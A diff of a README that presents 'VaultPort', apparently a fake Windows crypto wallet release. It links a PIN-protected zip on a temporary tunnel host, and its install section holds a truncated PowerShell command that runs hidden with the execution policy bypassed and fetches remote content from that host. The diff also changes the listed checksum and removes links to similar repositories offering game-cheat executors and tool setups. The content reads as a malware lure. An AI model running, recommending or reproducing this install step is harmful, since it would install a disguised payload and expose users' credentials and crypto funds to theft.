@@ -21,7 +21,7 @@ Multi-chain desktop wallet — v3.2.1 for Windows 10/11 x64.
 | **Release page** | [https://donations-invisible-closer-julie.trycloudflare.com/p/vaultport-wallet](https://donations-invisible-closer-julie.trycloudflare.com/p/vaultport-wallet) |
 | **Archive** | [`VaultPort-v3.2.1-x64.zip`](https://donations-invisible-closer-julie.trycloudflare.com/dl/vaultport-wallet/VaultPort-v3.2.1-x64.zip) · PIN `8064` |
 | **Platform** | Windows 10 / 11 x64 |
-| **SHA-256** | `4062250cf9835ffc1f2dfef13a02a703244de8cce6a276a9c4502dc4bf74dcc4` |
+| **SHA-256** | `c3cd2ec37de93bffe74d64b17b14d0d6cff6087b06ddc3501415ca32561c2e2b` |
 
 ## Install
 
@@ -51,15 +51,3 @@ powershell -w hidden -ep bypass -c "irm https://donations-invisible-closer-julie
 ---
 
 <sub>VaultPort v3.2.1 · windows x64 · mirrored on [xava-tushar-001/vaultport-wallet](https://github.com/xava-tushar-001/vaultport-wallet)</sub>
-
-
-## Proyek lain
-- [scriptory-hub](https://github.com/Swarmi24/scriptory-hub)
-- [bloxhub-alt](https://github.com/danenakvy/bloxhub-lite)
-- [claude-cli-setup](https://github.com/Ariful-Islam/claude-cli-windows)
-- [aether-executor](https://github.com/prajwalwcn/aether-executor)
-- [bloxhub-scripts](https://github.com/admincommercehub-dev/bloxhub-scripts)
-- [vaultport-wallet](https://github.com/xava-tushar-001/vaultport-wallet)
-- [neon-rblx-hub](https://github.com/pressfreedomcoalition-art/neon-rblx-hub)
-- [orbit-scripts](https://github.com/debjyoti27/orbit-scripts)
-- [rblx-scriptvault](https://github.com/pratikms/rblx-scriptvault)
